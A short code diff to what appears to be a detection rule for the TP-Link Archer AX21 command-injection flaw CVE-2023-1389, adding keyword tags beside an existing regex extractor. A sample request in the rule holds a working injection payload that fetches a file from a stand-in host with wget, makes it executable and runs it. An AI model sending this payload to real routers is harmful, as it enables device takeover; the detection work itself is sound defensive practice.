@@ -11,6 +11,7 @@ class Cve_2023_1389(Rule):
               # Whole path as a last resort so odd payloads are still recorded
               extract=(Extract('query', 'country', regex=r'\$\((.*)\)'), Extract('path'))),
     )
+    keywords = ('TP-Link', 'Archer AX21')
     samples = (
         Sample('GET', '/cgi-bin/luci/;stok=/locale?form=country&operation=write&country=$(cd+%2Ftmp%3B'
                       '+wget+http%3A%2F%2F203.0.113.5%2Fshk%3B+chmod+777+shk%3B+.%2Fshk+tplink)',
